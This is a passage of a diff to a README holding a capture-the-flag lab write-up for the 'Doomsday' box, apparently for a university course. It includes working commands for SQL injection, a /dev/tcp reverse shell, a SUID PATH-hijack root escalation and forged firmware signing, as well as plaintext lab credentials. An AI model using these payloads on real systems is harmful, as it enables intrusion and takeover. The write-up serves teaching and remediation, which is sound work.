+| 04 | SQL injection bypass | 6.1 | `screenshots/04-sqli.png` |
+| 05 | LOAD_FILE file read | 6.2 | `screenshots/05-loadfile.png` |
+| 06 | POP3 pivot | 7.2 | `screenshots/06-pop3.png` |
+| 07 | Archive extracted | 7.3 | `screenshots/07-zip.png` |
+| 08 | Radare2 patch | 8.1 | `screenshots/08-r2-patch.png` |
+| 09 | Auth bypass to dev shell | 8.2 | `screenshots/09-forge.png` |
+| 10 | Reverse shell | 9.1 | `screenshots/10-revshell.png` |
+| 11 | Root shell | 9.2 | `screenshots/11-root.png` |
+| 12 | Loot | 9.3 | `screenshots/12-loot.png` |
+| 13 | Firmware pushed | 10.3 | `screenshots/13-updatefw.png` |
+| 14 | Flag | 11 | `screenshots/14-flag.png` |
+
+---
+
+## 19. Appendix B — Evidence Folder
+
+All evidence is in the [`screenshots/`](screenshots/) folder. Every image is boxed in red with its label across the top, so the purpose of each capture is clear without reading the report.
+
 ```
-`CWE-20 / CWE-74 / CWE-287 / CWE-639`.
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #09 — The forged login</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the devTool showing account <code>pwn</code> created, then <b>"Login Successful" and the profile offering "1. Shell Access"</b> (proof the forge worked)</p>
-<img src="screenshots/09-forge.png" width="840" alt="09-forge.png">
-</div>
-
-### 7.3 Escape to a Stable Shell
-The dev shell whitelists only the first command word; a reverse shell is smuggled past it:
+Doomsday/
+├── README.md
+└── screenshots/
+    ├── 00-victory.png
+    ├── 01-network.png        (to add)
+    ├── 02-nmap.png
+    ├── 03-dirb.png
+    ├── 04-sqli.png
+    ├── 05-loadfile.png
+    ├── 06-pop3.png
+    ├── 07-zip.png
+    ├── 08-r2-patch.png
+    ├── 09-forge.png
+    ├── 10-revshell.png
+    ├── 11-root.png
+    ├── 12-loot.png
+    ├── 13-updatefw.png
+    └── 14-flag.png
 ```
-echo ok; bash -c 'bash -i >& /dev/tcp/192.168.56.103/4444 0>&1'
-```
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #10 — Reverse shell as `developer`</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>nc</code> listener receiving the connection and <code>id</code> showing <b><code>uid=1001(developer)</code></b></p>
-<img src="screenshots/10-revshell.png" width="840" alt="10-revshell.png">
-</div>
-
----
-
-## 8. Privilege Escalation to Root
-
-### 8.1 SUID `codesigner` PATH Hijack → root &nbsp;`[CWE-426]`
-`~/sandbox/bin/codesigner` is **SUID-root** and calls `date` with **no absolute path**. Hijacking `$PATH` runs our own `date` as root:
-```bash
-printf '#!/bin/bash\ncp /bin/bash /tmp/rootbash\nchmod 4755 /tmp/rootbash\n' > /tmp/.evil/date
-chmod +x /tmp/.evil/date; export PATH=/tmp/.evil:$PATH
-~/sandbox/bin/codesigner /tmp/test.txt   # error path runs our 'date' as root
-/tmp/rootbash -p                          # -> euid=0
-```
-
-### 8.2 Clean `uid=0` (needed for gpg)
-A `setreuid(0,0)` helper yields `uid=0(root) gid=0(root)` — **full root.** 👑
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #11 — Privilege escalation to root</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> running <code>/tmp/rootbash -p</code> then the helper, ending with <code>id</code> showing <b><code>uid=0(root) gid=0(root)</code></b></p>
-<img src="screenshots/11-root.png" width="840" alt="11-root.png">
-</div>
-
----
-
-## 9. Post-Exploitation & Loot
-
-As root, the admin's files revealed the final-stage assets:
-- **`/root/Documents/software.key`** — admin GPG signing key (RSA3072 [SC], expired 2021-12-08)
-- **`/home/stheno/Documents/Project Phoenix.pdf`** — the un-redacted ICBM spec & push procedure
-- **`.107` FTP account:** `softwareftp : 3VhBVunQYAS7Z5m8`
-- Device control files (`CLOCK`, `TEMPRQ`, `RQTHURST`, …) under `/home/stheno/src/system/`
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #12 — Root loot</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> <code>cat /root/.bash_history</code> or <code>ls -la /root/Documents/</code> showing <b><code>software.key</code> and <code>Project Phoenix.pdf</code></b></p>
-<img src="screenshots/12-loot.png" width="840" alt="12-loot.png">
-</div>
-
----
-
-## 10. Defusing the Doomsday Device
-
-*Project Phoenix* revealed three controllers (LLC, **Main Controller**, DC), where **only the Main Controller can be updated** via a CI pipeline, and the key weakness — **the S-35 systems must stay 10–30 °C or they fail.**
-
-### 10.1 Route to the firewalled device, write & sign firmware
-```bash
-ip route add 192.168.56.107 dev enp0s8 src 192.168.56.105
-```
-`LAUNCHFLAG` is **not a real interface** and `CLOCK` is **read-only** (red herrings). The working firmware is minimal — overheat the hardware + cut thrust using only documented writable files:
-```cpp
-#include <fstream>
-int main(){ std::ofstream("TEMPRQ")<<"1"; std::ofstream("RQTHURST")<<"0"; return 0; }
-```
-```bash
-gpg --batch --yes --pinentry-mode loopback --passphrase "" \
-    --faked-system-time "20200101T000000!" -s update.cpp   # sign with expired key, faked clock
-printf 'user softwareftp 3VhBVunQYAS7Z5m8\nbinary\nput update.cpp.gpg\nbye\n' | ftp -inv 192.168.56.107
-```
-
-### 10.2 The decisive fix — VM stability + timing
-Over-committed vCPUs had frozen the CI test (`rcu_sched` soft-lockups). **Reducing the device VM to 1 vCPU** made it stable, and an **auto-fire loop** deployed the instant the device booted. `UPDATEFW` then compiled and deployed the new Main Controller, **overheating and neutralising all ten S-35s.**
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #13 — Firmware deploy (UPDATEFW)</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the control-interface output showing <code>UPDATEFW</code> accepted — <b>"MOVED CODE TO SANDBOX FOR TESTING"</b> / the test result — after the FTP upload succeeds</p>
-<img src="screenshots/13-updatefw.png" width="840" alt="13-updatefw.png">
-</div>
-
----
-
-## 11. The Flag
-
-With the device disabled, `flag.php` (a proxy to `http://192.168.56.107/flag/flag.html`) flips to the victory page:
-```bash
-wget -qO- http://192.168.56.105/flag.php
-```
-> **`Congrats on finishing Doomsday!`** &nbsp;— *~c0rruptedb1t*
-
-🏆 **Box complete: root + doomsday device defused + flag captured.**
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #14 — THE FLAG</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the final <code>wget -qO- http://192.168.56.105/flag.php</code> (or browser) output — the <b>"Congrats on finishing Doomsday! ~c0rruptedb1t"</b> victory screen</p>
-<img src="screenshots/14-flag.png" width="840" alt="14-flag.png">
-</div>
-
----
-
-## 12. Vulnerability Summary & CWE Mapping
-
-| # | Vulnerability | Location | Severity | CWE |
-|---|---|---|---|---|
-| V1 | SQL Injection (auth bypass) | `/login/index.php` | **Critical** | CWE-89 |
-| V2 | SQL Injection (UNION exfiltration) | `qUser` param | **Critical** | CWE-89 |
-| V3 | Arbitrary File Read (`LOAD_FILE`) | `qUser` param | **High** | CWE-73 / CWE-22 |
-| V4 | Hard-coded DB credentials | `index.php` | **High** | CWE-798 |
-| V5 | Weak MD5 password hashes | `users` DB | **High** | CWE-916 |
-| V6 | Credential reuse & secrets in mail | POP3 | **Medium** | CWE-200 / CWE-312 |
-| V7 | **Auth bypass via unsanitised approval flag** | `SthenoDevTool` | **Critical** | CWE-20 / CWE-74 / CWE-287 / CWE-639 |
-| V8 | SUID binary with relative-path exec | `codesigner` | **High** | CWE-426 |
-| V9 | Forgeable / expired firmware signing | ICBM CI | **Critical** | CWE-347 / CWE-295 |
-
----
-
-## 13. Remediation Recommendations
-
-1. **Parameterise all SQL queries**; disable the MySQL `FILE` privilege — V1–V3.
-2. **Remove hard-coded credentials**; use a secrets vault — V4.
-3. **Replace MD5** with bcrypt/argon2 — V5.
-4. **Eliminate credential reuse** and remove secrets from mailboxes — V6.
-5. **Sanitise `:`/`+` in `SaveUser`** and validate approval server-side against a trusted store — V7.
-6. **Use absolute paths in SUID binaries** and drop privileges before `exec` — V8.
-7. **Reject expired signing keys**; verify firmware against a current, hardware-rooted key — V9.
-
----
-
-## 14. Lessons Learned
-
-- **Chaining beats single exploits** — the win linked web, mail, crypto, binary, and supply-chain flaws.
-- **Reverse engineering is a core VA skill** — the auth-bypass, SUID path, and busy-loop fix all came from assembly.
-- **Read the spec, then discard red herrings** — `LAUNCHFLAG`/`CLOCK` were dead ends; the spec pointed to temperature as the kill-switch.
-- **Infrastructure matters** — the final step was blocked purely by **VM CPU over-commit** freezing the CI; right-sizing the device VM to 1 vCPU let the exploit land.
-- **Persistence pays** — this final defusal is the step most write-ups of this box never complete.
-
----
-
-## Appendix: Commands & Payloads
-
-```bash
-# Recon
-nmap -sS -sV -p- -T4 192.168.56.105
-dirb http://192.168.56.105/ /usr/share/wordlists/dirb/big.txt
-
-# SQLi
-Username: admin' -- -
-' UNION SELECT LOAD_FILE('/etc/passwd')-- -
-
-# Crack + pivot
-john --format=raw-md5 hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt   # robert:dexter
-nc 192.168.56.105 110   # USER robert / PASS dexter / LIST / RETR
-7z x SthenoDev.zip      # pw: 5Ve4QVgqrtmCbBfwWDh6QyTz3baLf6
-
-# Reverse engineering (radare2, 4 patches)
-r2 -w ./SthenoDevTool   # patch 0x3e3e, 0x65fd, 0x3c1f, 0x6b1f
-
-# Auth-bypass forge
-Create: pwn / pwned+1    # stored pwn:pwned+1+0
-Login:  pwn / pwned      # isApproved()==TRUE -> Shell Access
-
-# Reverse shell escape
-echo ok; bash -c 'bash -i >& /dev/tcp/192.168.56.103/4444 0>&1'
-
-# Privesc: /tmp/.evil/date PATH hijack -> codesigner -> /tmp/rootbash -p -> setreuid helper -> uid=0
-
-# Defuse the device (from stheno as root)
-ip route replace 192.168.56.107 dev enp0s8 src 192.168.56.105
-# update.cpp: std::ofstream("TEMPRQ")<<"1"; std::ofstream("RQTHURST")<<"0";
-gpg --batch --yes --pinentry-mode loopback --passphrase "" --faked-system-time "20200101T000000!" -s update.cpp
-printf 'user softwareftp 3VhBVunQYAS7Z5m8\nbinary\nput update.cpp.gpg\nbye\n' | ftp -inv 192.168.56.107
-printf 'UPDATEFW\nCKTESTCD\nCKICBMST\nSTOPCONN\n' | nc 192.168.56.107 20507
-
-# Flag
-wget -qO- http://192.168.56.105/flag.php   # Congrats on finishing Doomsday!
-```
-
----
-
-<div align="center">
-
-### ⚠️ *All testing was conducted exclusively against isolated, self-owned lab virtual machines for educational purposes under the IKB21403 Vulnerability Analysis course.*
-
-## 🏆 Doomsday: 1 — FULLY COMPLETED (root + device defused + flag) 🏆
-
-**— End of Report —**
-
-</div>
